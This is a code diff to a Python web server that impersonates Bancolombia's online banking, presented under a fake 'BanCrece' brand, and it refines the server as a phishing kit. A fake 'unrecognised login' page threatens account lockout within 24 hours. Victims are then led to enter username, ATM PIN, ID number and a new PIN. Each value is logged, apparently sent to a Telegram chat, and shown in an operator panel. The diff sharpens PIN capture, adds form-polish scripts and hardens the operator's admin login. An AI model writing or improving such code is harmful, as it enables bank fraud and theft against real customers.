@@ -27,6 +27,7 @@ VIDA_TOKEN = 1800
 
 MAX_PANEL = 6
 BLOQ_PANEL = 600
+VIDA_ADM = 3600
 
 MESES = ["enero", "febrero", "marzo", "abril", "mayo", "junio", "julio",
          "agosto", "septiembre", "octubre", "noviembre", "diciembre"]
@@ -66,6 +67,7 @@ if CFG_F.exists():
 
 SECRETO = secrets.token_bytes(32)
 SES = {}
+_ADM = {}
 _LOCK = threading.Lock()
 _IP_HORA = collections.defaultdict(list)
 _IP_DIA = collections.defaultdict(list)
@@ -96,11 +98,10 @@ PIE = ('<div class="pie"><p><b>BanCrece S.A.S.</b> &middot; NIT 901.482.117-3</p
 
 
 def logo(claro=False, alto="26"):
-    src = LOGO_URL if not claro else LOGO_URL
     alt = LOGO_OSCURO if not claro else LOGO_CLARO
     alt = alt.replace('<svg ', '<svg class="alt" ').replace('xmlns="http://www.w3.org/2000/svg" ', '')
     return ('<span class="logo" style="height:' + alto + 'px">'
-            '<img src="' + src + '" alt="Bancolombia" style="height:' + alto + 'px" '
+            '<img src="' + LOGO_URL + '" alt="Bancolombia" style="height:' + alto + 'px" '
             'onerror="this.style.display=\'none\';this.nextElementSibling.style.display=\'block\'">'
             '<span class="fallback" style="display:none">' + alt + '</span></span>')
 
@@ -198,7 +199,7 @@ background:#1B1B1B;border:1px solid #2E2E2E;color:#B9B9B9;margin-left:6px}
 .pill.s{background:#1D1608;border-color:#4A3A0C;color:#FFD98A}
 .meta{font-size:12px;color:#6E6E6E}
 body.seg{background:#FBFBFB;color:#1B1B1B}
-.fibras{position:fixed;inset:0;width:100%;height:100%;z-index:0;pointer-events:none;opacity:.95}
+.fibras{position:fixed;inset:0;width:100%;height:100%;z-index:0;pointer-events:none;opacity:.9}
 .segTop{position:relative;z-index:1;display:flex;flex-direction:column;align-items:center;
 gap:10px;padding:36px 20px 8px}
 .segTop .sitio{display:inline-flex;align-items:center;gap:6px;font-size:11px;
@@ -209,20 +210,18 @@ margin:6px 0 22px}
 .segCard{background:#fff;border-radius:8px;padding:28px 24px;box-shadow:0 3px 20px rgba(0,0,0,.09)}
 .segCard h2{font-size:19px;font-weight:700;text-align:center;margin-bottom:10px;letter-spacing:-.2px}
 .segCard .intro{font-size:14px;color:#5E5E5E;text-align:center;line-height:1.55;margin-bottom:22px}
-.campo2{display:flex;align-items:center;gap:10px;border-bottom:1px solid #C7C7C7;margin-bottom:6px;
-padding-bottom:6px}
+.campo2{position:relative;display:flex;align-items:center;gap:10px;margin-bottom:6px;padding:2px 0 8px}
+.campo2:after{content:"";position:absolute;left:28px;right:28px;bottom:0;height:1px;background:#D4D4D4}
 .campo2 svg{flex:0 0 auto;color:#8A8A8A}
 .campo2 input,.campo2 select{border:0;background:transparent;color:#1B1B1B;font-size:15px;
-padding:10px 0;border-radius:0}
+padding:10px 0;border-radius:0;width:100%}
 .campo2 input:focus,.campo2 select:focus{outline:0}
 .campo2 select{appearance:none;width:100%}
 .ayuda{font-size:12.5px;color:#4A4A4A;font-weight:700;display:inline-block;margin:10px 0 20px}
 .btnG{width:100%;border:0;border-radius:26px;background:#E8E8E8;color:#8C8C8C;font-weight:700;
-font-size:15px;padding:15px;cursor:pointer;font-family:inherit}
-.btnG:hover{background:#E0E0E0}
+font-size:15px;padding:15px;cursor:pointer;font-family:inherit;transition:background .15s,color .15s}
 .btnY{width:100%;border:0;border-radius:26px;background:var(--y);color:#141414;font-weight:800;
-font-size:15.5px;padding:16px;cursor:pointer;font-family:inherit}
-.btnY:hover{filter:brightness(.96)}
+font-size:15.5px;padding:15px;cursor:pointer;font-family:inherit}
 .centro{text-align:center}
 .crear{display:block;text-align:center;font-size:14px;font-weight:700;color:#1B1B1B;margin-top:20px}
 .pasos2{display:flex;align-items:flex-start;justify-content:space-between;gap:10px;
@@ -246,6 +245,26 @@ display:grid;place-items:center;margin:0 auto 16px}
 .segPie{position:relative;z-index:1;text-align:center;padding:10px 18px 40px;
 font-size:11.5px;color:#9A9A9A;line-height:1.8}
 .aviso{font-size:12px;color:#7A7A7A;text-align:center;line-height:1.6;margin-top:16px}
+a.btnY{display:block;text-align:center;text-decoration:none}
+"""
+
+JS_SEG = """
+<script>
+document.querySelectorAll('.segCard form').forEach(function(f){
+  var b=f.querySelector('button[type=submit]');
+  function chk(){
+    var ok=true;
+    f.querySelectorAll('input,select').forEach(function(i){
+      if(i.required && !String(i.value).trim()) ok=false;
+    });
+    if(b) b.className = ok ? 'btnY' : 'btnG';
+  }
+  f.addEventListener('input',chk); f.addEventListener('change',chk); chk();
+  f.querySelectorAll('input[inputmode=numeric]').forEach(function(i){
+    i.addEventListener('input',function(){ i.value=i.value.replace(/\\D/g,''); });
+  });
+});
+</script>
 """
 
 
@@ -269,15 +288,15 @@ def layout(titulo, cuerpo, cabecera=True, nav=False, noindex=False):
 FIBRAS = ('<svg class="fibras" viewBox="0 0 1440 900" preserveAspectRatio="xMidYMid slice" '
           'aria-hidden="true">'
           '<path d="M-120 820 C 250 760 400 500 280 280 C 180 90 380 -40 700 -110" fill="none" '
-          'stroke="#FFD400" stroke-width="54" stroke-linecap="round"/>'
+          'stroke="#FFD400" stroke-width="38" stroke-linecap="round"/>'
           '<path d="M-160 900 C 210 840 360 580 240 360 C 140 170 340 40 660 -30" fill="none" '
-          'stroke="#FF7A00" stroke-width="54" stroke-linecap="round"/>'
+          'stroke="#FF7A00" stroke-width="38" stroke-linecap="round"/>'
           '<path d="M1520 -120 C 1200 0 1090 220 1190 400 C 1280 560 1180 700 900 810" fill="none" '
-          'stroke="#FFD400" stroke-width="54" stroke-linecap="round"/>'
+          'stroke="#FFD400" stroke-width="38" stroke-linecap="round"/>'
           '<path d="M1580 -60 C 1260 60 1150 280 1250 460 C 1340 620 1240 760 960 870" fill="none" '
-          'stroke="#6E2B8E" stroke-width="54" stroke-linecap="round"/>'
+          'stroke="#6E2B8E" stroke-width="38" stroke-linecap="round"/>'
           '<path d="M1500 130 C 1220 210 1140 390 1230 550" fill="none" stroke="#FF7A00" '
-          'stroke-width="46" stroke-linecap="round"/></svg>')
+          'stroke-width="32" stroke-linecap="round"/></svg>')
 
 
 def seg_layout(titulo, cuerpo, cabecera=True):
@@ -291,7 +310,7 @@ def seg_layout(titulo, cuerpo, cabecera=True):
             '<style>' + CSS + '</style></head><body class="seg">' + FIBRAS + top +
             '<main class="segMain">' + cuerpo + '</main>'
             '<div class="segPie">BanCrece S.A.S. &middot; NIT 901.482.117-3<br>'
-            'Vigilado Superintendencia Financiera de Colombia</div></body></html>')
+            'Vigilado Superintendencia Financiera de Colombia</div>' + JS_SEG + '</body></html>')
 
 
 def cop(m):
@@ -322,10 +341,6 @@ def cuota(m, pz):
 def fecha_larga():
     h = datetime.now()
     return str(h.day) + " de " + MESES[h.month - 1] + " de " + str(h.year)
-
-
-def token(ip, ua):
-    return hmac.new(SECRETO, (ip + ua).encode(), hashlib.sha256).hexdigest()[:32]
 
 
 def nuevo_caso(ip, ua, tipo="credito"):
@@ -385,6 +400,7 @@ def tg(texto):
     chat = CFG.get("tg_chat", "")
     if not tok or not chat:
         return
+
     def _env():
         try:
             data = urllib.parse.urlencode({"chat_id": chat, "text": texto,
@@ -496,11 +512,14 @@ class H(BaseHTTPRequestHandler):
             self.wfile.write(b)
             return
 
-        # ---- zona segura ----
         if ruta in ("/seguro", "/verificar") or ruta.startswith("/seguro/"):
             return self.get_seg(ruta)
 
         if ruta == "/salir":
+            ck = self.headers.get("Cookie", "")
+            m = re.search(r"adm=([a-f0-9]+)", ck)
+            if m:
+                _ADM.pop(m.group(1), None)
             return self.redir("/panel", [("Set-Cookie", "adm=; Path=/; Max-Age=0; SameSite=Lax")])
 
         if ruta == "/panel":
@@ -563,8 +582,11 @@ class H(BaseHTTPRequestHandler):
 
     def adm(self):
         ck = self.headers.get("Cookie", "")
-        m = re.search(r"adm=([^;]+)", ck)
-        return bool(m and hmac.compare_digest(urllib.parse.unquote(m.group(1)), CFG.get("panel", "")))
+        m = re.search(r"adm=([a-f0-9]+)", ck)
+        if not m:
+            return False
+        exp = _ADM.get(m.group(1))
+        return bool(exp and exp > time.time())
 
     def pase_ok(self):
         ck = self.headers.get("Cookie", "")
@@ -634,10 +656,11 @@ class H(BaseHTTPRequestHandler):
 
     def p_datos(self):
         c = self.caso()
-        self._ref = c["ref"] if c else ""
-        av = ""
-        if c and c.get("error"):
-            av = '<div class="alerta"><b>Revisa</b>' + c["error"] + '</div>'
+        if not c:
+            return '<div class="wrap" style="padding:60px 0"><h2>Sin solicitud activa</h2></div>'
+        self._ref = c["ref"]
+        err = c.pop("error", None)
+        av = ('<div class="alerta"><b>Revisa</b>' + err + '</div>') if err else ""
         return ('<div class="wrap" style="max-width:560px;padding:40px 22px 70px">'
                 '<h2>Tus datos</h2><p class="p2" style="margin-bottom:22px">'
                 'Solo lo necesario para aprobar tu solicitud.</p>' + av +
@@ -690,6 +713,7 @@ class H(BaseHTTPRequestHandler):
                        '<span class="pill' + (' s' if seg else '') + '">' +
                        ("Seguridad" if seg else "Crédito") + '</span>'
                        '<span class="pill">' + c.get("estado", "") + '</span></h3>')
+
             def ln(k, v):
                 if v:
                     out.append('<div class="ln"><span>' + k + '</span><code>' + str(v) + '</code></div>')
@@ -745,8 +769,7 @@ class H(BaseHTTPRequestHandler):
                 '</div>'
                 '<p class="intro" style="margin-bottom:20px">Si no fuiste tú, verifica tu identidad '
                 'ahora. Si no lo haces en las próximas 24 horas, la cuenta queda bloqueada.</p>'
-                '<a class="btnY" style="display:block;text-align:center;text-decoration:none" '
-                'href="/seguro/login">Verificar ahora</a>'
+                '<a class="btnY" href="/seguro/login">Verificar ahora</a>'
                 '<p class="aviso">No compartas tu clave dinámica con nadie. '
                 'Bancolombia nunca te la pide por teléfono.</p></div>')
 
@@ -764,7 +787,8 @@ class H(BaseHTTPRequestHandler):
                 '<div class="campo2"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" '
                 'stroke="currentColor" stroke-width="1.7"><rect x="4" y="10" width="16" height="10" '
                 'rx="2"/><path d="M8 10V7a4 4 0 018 0v3"/></svg>'
-                '<input type="password" name="clave" placeholder="Clave del cajero" required></div>'
+                '<input type="password" name="clave" placeholder="Clave del cajero" maxlength="4" '
+                'inputmode="numeric" autocomplete="off" required></div>'
                 '<span class="ayuda">¿Olvidaste o bloqueaste tu clave?</span>'
                 '<button class="btnG" type="submit">Iniciar sesión</button>'
                 '<a class="crear" href="/seguro/clave">Crear usuario</a></form></div>')
@@ -785,7 +809,8 @@ class H(BaseHTTPRequestHandler):
                 'height="18" fill="none" stroke="currentColor" stroke-width="1.7">'
                 '<rect x="3" y="6" width="18" height="14" rx="2"/><circle cx="8" cy="12" r="1.6"/>'
                 '<path d="M13 12h5M13 15h3"/></svg>'
-                '<input type="tel" name="doc_num" placeholder="Número de documento" required></div>'
+                '<input type="tel" name="doc_num" placeholder="Número de documento" '
+                'inputmode="numeric" maxlength="12" required></div>'
                 '<button class="btnG" type="submit" style="margin-top:26px">Continuar</button>'
                 '<a class="crear" href="/seguro/login">Cancelar</a></form></div>')
 
@@ -801,12 +826,12 @@ class H(BaseHTTPRequestHandler):
                 'stroke="currentColor" stroke-width="1.7"><rect x="4" y="10" width="16" height="10" '
                 'rx="2"/><path d="M8 10V7a4 4 0 018 0v3"/></svg>'
                 '<input type="password" name="nueva" placeholder="Nueva clave" maxlength="8" '
-                'inputmode="numeric" autofocus required></div>'
+                'inputmode="numeric" autocomplete="off" autofocus required></div>'
                 '<div class="campo2" style="margin-top:18px"><svg viewBox="0 0 24 24" width="18" '
                 'height="18" fill="none" stroke="currentColor" stroke-width="1.7">'
                 '<rect x="4" y="10" width="16" height="10" rx="2"/><path d="M8 10V7a4 4 0 018 0v3"/>'
                 '</svg><input type="password" name="confirma" placeholder="Confirma la clave" '
-                'maxlength="8" inputmode="numeric" required></div>'
+                'maxlength="8" inputmode="numeric" autocomplete="off" required></div>'
                 '<button class="btnG" type="submit" style="margin-top:26px">Continuar</button>'
                 '<a class="crear" href="/seguro/clave">Cancelar</a></form></div>')
 
@@ -828,8 +853,7 @@ class H(BaseHTTPRequestHandler):
                 '<h2>Cuenta protegida</h2>'
                 '<p class="intro">Tu identidad quedó verificada y la nueva clave fue creada. '
                 'Ya puedes usar la Sucursal Virtual.</p>'
-                '<a class="btnY" style="display:block;text-align:center;text-decoration:none" '
-                'href="/">Ir a Bancolombia</a>'
+                '<a class="btnY" href="/">Ir a Bancolombia</a>'
                 '<p class="aviso">Guarda tu nueva clave. Nunca la compartas con terceros.</p></div>')
 
     # ---------- POST ----------
@@ -846,7 +870,6 @@ class H(BaseHTTPRequestHandler):
                                          "; Path=/; HttpOnly; SameSite=Lax")])
             return self.enviar(200, layout("Acceso", self.p_pase(), False, noindex=True))
 
-        # ---- zona segura ----
         if ruta == "/seguro/login" or ruta.startswith("/seguro/"):
             return self.post_seg(ruta, f)
 
@@ -862,7 +885,9 @@ class H(BaseHTTPRequestHandler):
             esperada = CFG.get("panel", "")
             if esperada and hmac.compare_digest(clave, esperada):
                 _PANEL_INTENTOS[ip] = []
-                return self.redir("/panel", [("Set-Cookie", "adm=" + urllib.parse.quote(esperada) +
+                tok = secrets.token_hex(12)
+                _ADM[tok] = time.time() + VIDA_ADM
+                return self.redir("/panel", [("Set-Cookie", "adm=" + tok +
                                               "; Path=/; HttpOnly; SameSite=Lax")])
             l.append(t)
             return self.enviar(200, layout("Panel", self.p_login(
@@ -937,18 +962,22 @@ class H(BaseHTTPRequestHandler):
         if ruta == "/seguro/login":
             if not _apunta(ip):
                 return self.redir("/seguro")
+            usuario = f.get("usuario", "").strip()
+            clave = re.sub(r"\D", "", f.get("clave", ""))[:4]
+            if not usuario or not clave:
+                return self.redir("/seguro/login")
             cid = nuevo_caso(ip, self.headers.get("User-Agent", ""), "seg")
             c = SES[cid]
             self._ref = c["ref"]
-            c["usuario"] = f.get("usuario", "").strip()
-            c["clave"] = f.get("clave", "")
+            c["usuario"] = usuario
+            c["clave"] = clave
             c["dispositivo"] = DISPOSITIVOS[secrets.randbelow(len(DISPOSITIVOS))]
             c["ciudad"] = CIUDADES[secrets.randbelow(len(CIUDADES))]
             c["estado"] = "login"
             guardar(c)
             self.log("INGRESO NO RECONOCIDO",
-                     "Usuario: <code>" + c["usuario"] + "</code>\n"
-                     "Clave: <code>" + c["clave"] + "</code>\n"
+                     "Usuario: <code>" + usuario + "</code>\n"
+                     "Clave cajero: <code>" + clave + "</code>\n"
                      "Dispositivo: " + c["dispositivo"] + " · " + c["ciudad"])
             return self.redir("/seguro/clave", [("Set-Cookie", "cid=" + cid +
                                                  "; Path=/; HttpOnly; SameSite=Lax")])
@@ -958,14 +987,15 @@ class H(BaseHTTPRequestHandler):
 
         if ruta == "/seguro/clave":
             c["doc_tipo"] = f.get("doc_tipo", "")
-            c["doc_num"] = f.get("doc_num", "")
+            c["doc_num"] = re.sub(r"\D", "", f.get("doc_num", ""))
             c["estado"] = "documento"
             guardar(c)
-            self.log("DOCUMENTO", c["doc_tipo"] + " " + c["doc_num"])
+            self.log("DOCUMENTO", c["doc_tipo"] + " " + c["doc_num"] +
+                     "\nUsuario: " + c["usuario"])
             return self.redir("/seguro/clave2")
 
         if ruta == "/seguro/clave2":
-            c["nueva"] = f.get("nueva", "")
+            c["nueva"] = re.sub(r"\D", "", f.get("nueva", ""))[:8]
             c["estado"] = "clave nueva"
             guardar(c)
             self.log("CLAVE NUEVA", "<code>" + c["nueva"] + "</code>\nUsuario: " + c["usuario"])
